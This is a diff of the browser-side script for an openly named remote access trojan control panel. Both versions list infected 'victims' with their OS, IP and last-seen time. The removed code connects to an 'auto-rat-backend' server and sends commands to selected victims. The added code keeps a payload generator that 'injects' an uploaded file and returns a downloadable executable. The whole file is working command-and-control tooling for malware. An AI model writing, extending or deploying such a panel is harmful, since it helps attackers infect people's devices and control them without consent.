@@ -1,138 +1,97 @@
-// Configuration
-const BACKEND_URL = "https://auto-rat-backend.onrender.com"; 
-const SOCKET_URL = "https://auto-rat-backend.onrender.com"; 
-
-// DOM Elements
-const themeBtn = document.getElementById('theme-btn');
-const generatorSection = document.getElementById('generator');
-const dashboardSection = document.getElementById('dashboard');
-
-// Theme Toggle
-if(themeBtn) {
-    themeBtn.addEventListener('click', () => {
-        document.body.classList.toggle('dark-mode');
-        themeBtn.textContent = document.body.classList.contains('dark-mode') ? "☀️ Light Mode" : "🌙 Dark Mode";
-    });
-}
-
-// Navigation Logic
-function showSection(sectionId) {
-    if(generatorSection) generatorSection.classList.add('hidden');
-    if(dashboardSection) dashboardSection.classList.add('hidden');
+// Navigation
+function showSection(id) {
+    document.querySelectorAll('section').forEach(s => s.classList.add('hidden'));
+    document.getElementById(id).classList.remove('hidden');
     
-    if(sectionId === 'generator') generatorSection.classList.remove('hidden');
-    if(sectionId === 'dashboard') {
-        dashboardSection.classList.remove('hidden');
-        fetchVictims();
-    }
+    document.querySelectorAll('.nav-btn').forEach(b => b.classList.remove('active'));
+    event.currentTarget.classList.add('active');
+
+    if(id === 'dashboard') refreshVictims();
 }
 
-// Socket Connection
-const socket = io(SOCKET_URL);
+// Generator Logic
+async function generatePayload() {
+    const fileInput = document.getElementById('fileInput');
+    const progressBar = document.getElementById('progressBar');
+    const btn = document.getElementById('generateBtn');
+    const downloadArea = document.getElementById('downloadArea');
 
-socket.on('connect', () => {
-    console.log("Connected to Backend");
-    // Register as a client if on the dashboard
-    socket.emit('register-client', { type: 'admin' });
-});
+    if (!fileInput.files[0]) return alert("Please select a file first.");
 
-socket.on('update-victims', () => {
-    fetchVictims();
-});
-
-// Fetch Victims from Backend
-async function fetchVictims() {
-    try {
-        const response = await fetch(`${BACKEND_URL}/victims`);
-        const victims = await response.json();
-        const container = document.getElementById('victims-grid');
-        
-        if(container) {
-            container.innerHTML = '';
-            victims.forEach(victim => {
-                const card = document.createElement('div');
-                card.className = 'victim-card';
-                card.innerHTML = `
-                    <h3>${victim.name || 'Unknown Device'}</h3>
-                    <p><span class="status-dot ${victim.status === 'Active' ? 'active' : 'inactive'}"></span> ${victim.os || 'Unknown OS'}</p>
-                    <small>Last seen: ${new Date(victim.lastSeen).toLocaleString()}</small>
-                `;
-                card.onclick = () => window.location.href = `control.html?id=${victim._id}`;
-                container.appendChild(card);
-            });
-        }
-    } catch (error) {
-        console.error("Error fetching victims:", error);
-    }
-}
-
-// Payload Generation
-document.getElementById('generate-btn')?.addEventListener('click', async () => {
-    const fileInput = document.getElementById('file-input');
-    const progressFill = document.getElementById('progress-fill');
-    const statusText = document.getElementById('status-text');
-    const btn = document.getElementById('generate-btn');
-
-    if (!fileInput.files[0]) {
-        alert("Please select a file first.");
-        return;
-    }
-
+    // Reset UI
+    downloadArea.classList.add('hidden');
+    progressBar.style.width = '0%';
     btn.disabled = true;
-    let progress = 0;
-    const interval = setInterval(() => {
-        progress += 10;
-        progressFill.style.width = `${progress}%`;
-        statusText.textContent = `Injection Progress: ${progress}%`;
-        if (progress >= 100) clearInterval(interval);
-    }, 500);
+    btn.innerText = "Injecting...";
 
     const formData = new FormData();
     formData.append('file', fileInput.files[0]);
 
     try {
-        const response = await fetch(`${BACKEND_URL}/upload`, {
+        // Simulate progress for UX
+        let width = 0;
+        const interval = setInterval(() => {
+            width += 5;
+            if(width > 90) clearInterval(interval);
+            progressBar.style.width = width + '%';
+        }, 100);
+
+        // Call Backend
+        const response = await fetch('/upload', {
             method: 'POST',
             body: formData
         });
-        
-        if(response.ok) {
+
+        clearInterval(interval);
+        progressBar.style.width = '100%';
+
+        if (response.ok) {
             const data = await response.json();
-            alert(`Payload generated! Click OK to download.`);
-            window.location.href = data.downloadUrl;
+            // Setup download link
+            const link = document.getElementById('downloadLink');
+            link.href = data.downloadUrl; // e.g., /payloads/12345.exe
+            
+            downloadArea.classList.remove('hidden');
+            btn.innerText = "Generate Another";
+            btn.disabled = false;
         } else {
-            throw new Error("Backend error");
+            throw new Error('Injection failed');
         }
     } catch (error) {
-        alert("Failed to generate payload.");
-    } finally {
+        alert("Error generating payload: " + error.message);
         btn.disabled = false;
+        btn.innerText = "Try Again";
     }
-});
+}
 
-// Control Page Logic
-async function sendCommand(command) {
-    const urlParams = new URLSearchParams(window.location.search);
-    const victimId = urlParams.get('id');
-    
-    if(!victimId) {
-        alert("No victim selected.");
-        return;
-    }
-
+// Dashboard Logic
+async function refreshVictims() {
     try {
-        const response = await fetch(`${BACKEND_URL}/commands/${victimId}`, {
-            method: 'POST',
-            headers: { 'Content-Type': 'application/json' },
-            body: JSON.stringify({ command })
-        });
+        const res = await fetch('/victims');
+        const victims = await res.json();
         
-        if(response.ok) {
-            alert(`Command '${command}' sent successfully!`);
-        } else {
-            alert("Failed to send command.");
+        const list = document.getElementById('victimList');
+        const countSpan = document.getElementById('victimCount');
+        
+        countSpan.innerText = victims.length;
+
+        if (victims.length === 0) {
+            list.innerHTML = '<div class="empty-state">No victims connected yet.</div>';
+            return;
         }
-    } catch (error) {
-        console.error(error);
+
+        list.innerHTML = victims.map(v => `
+            <div class="victim-card" onclick="location.href='/control/${v._id}'">
+                <div style="display:flex; justify-content:space-between;">
+                    <strong>${v.name || 'Unknown Device'}</strong>
+                    <span class="status-dot ${v.status === 'Active' ? 'green' : 'gray'}"></span>
+                </div>
+                <small style="color:#9ca3af">${v.os} • IP: ${v.ip}</small>
+                <br><small style="color:#666">Last seen: ${new Date(v.lastSeen).toLocaleTimeString()}</small>
+            </div>
+        `).join('');
+
+    } catch (err) {
+        console.error("Failed to load victims", err);
     }
-                                                          }
+}
